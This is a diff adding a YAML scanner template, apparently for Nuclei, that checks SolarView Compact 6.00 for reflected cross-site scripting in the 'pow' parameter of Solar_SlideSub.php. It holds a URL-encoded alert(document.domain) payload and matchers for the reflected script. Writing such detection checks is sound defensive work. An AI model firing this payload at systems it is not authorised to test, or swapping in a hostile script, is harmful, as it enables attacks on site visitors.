@@ -1,0 +1,29 @@
+id: solarview-compact-pow-xss
+info:
+  name: SolarView Compact 6.00 - 'pow' Cross-Site Scripting
+  severity: high
+  tags:
+  - xss
+  - solarview
+  - edb
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/Solar_SlideSub.php?id=4&play=1&pow=sds%22%3E%3Cscript%3Ealert(document.domain)%3C/script%3E%3C%22&bgcolor=green'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - <script>alert(document.domain)</script><"">
+    - SolarView
+  - type: word
+    part: header
+    condition: or
+    words:
+    - text/html
+  - type: status
+    status:
+    - 200
